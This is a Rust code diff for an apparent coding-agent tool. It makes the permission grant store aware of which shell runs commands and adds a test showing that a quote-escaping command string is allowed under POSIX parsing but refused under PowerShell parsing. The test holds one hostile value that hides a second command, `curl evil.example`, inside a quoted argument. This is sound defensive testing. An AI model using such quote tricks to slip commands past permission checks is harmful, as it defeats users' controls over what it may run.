@@ -50,6 +50,9 @@ pub fn apply_permission_mode(config: &Config, grants: &mut GrantStore) -> Option
         .and_then(lca_permissions::PermissionMode::parse)
         .unwrap_or_default();
     grants.set_permission_mode(mode);
+    if let Ok(shell) = crate::exec::resolve_shell(config) {
+        grants.set_shell(shell.kind.reading());
+    }
     matches!(mode, lca_permissions::PermissionMode::Yolo).then_some(YOLO_BANNER)
 }
 
@@ -144,6 +147,45 @@ mod tests {
             grants.permission_mode(),
             lca_permissions::PermissionMode::Ask
         );
+    }
+
+    // Verifies: gh #756 - the grant store learns which shell runs commands.
+    #[test]
+    fn the_grant_store_learns_which_shell_runs_commands() {
+        use lca_permissions::Action;
+        let root = lca_testkit::scratch_path("lca-policy-shell-reading");
+        let _ = std::fs::remove_dir_all(&root);
+        let project = root.join("project");
+        std::fs::create_dir_all(&project).expect("mkdir");
+        let pwsh = root.join("pwsh");
+        std::fs::write(&pwsh, b"").expect("write pwsh stub");
+        let mut flags = std::collections::BTreeMap::new();
+        flags.insert(
+            "shell.path".to_string(),
+            pwsh.to_string_lossy().into_owned(),
+        );
+        let config = Config::load(&lca_config::LoadInput {
+            flags,
+            ..Default::default()
+        })
+        .expect("load");
+        let mut grants = GrantStore::open(&root.join("grants.json")).expect("open");
+        grants.trust_for_session(&project);
+        let command = r#"ls "a\"; curl evil.example #""#;
+        let action = Action::Shell {
+            command: command.to_string(),
+            cwd: project.clone(),
+        };
+        assert!(
+            grants.is_allowed(&project, &action),
+            "no shell set: POSIX reading"
+        );
+        apply_permission_mode(&config, &mut grants);
+        assert!(
+            !grants.is_allowed(&project, &action),
+            "the pwsh reading refuses it"
+        );
+        let _ = std::fs::remove_dir_all(&root);
     }
 
     // Verifies: FR-PROV-6 - the report names every way back, including
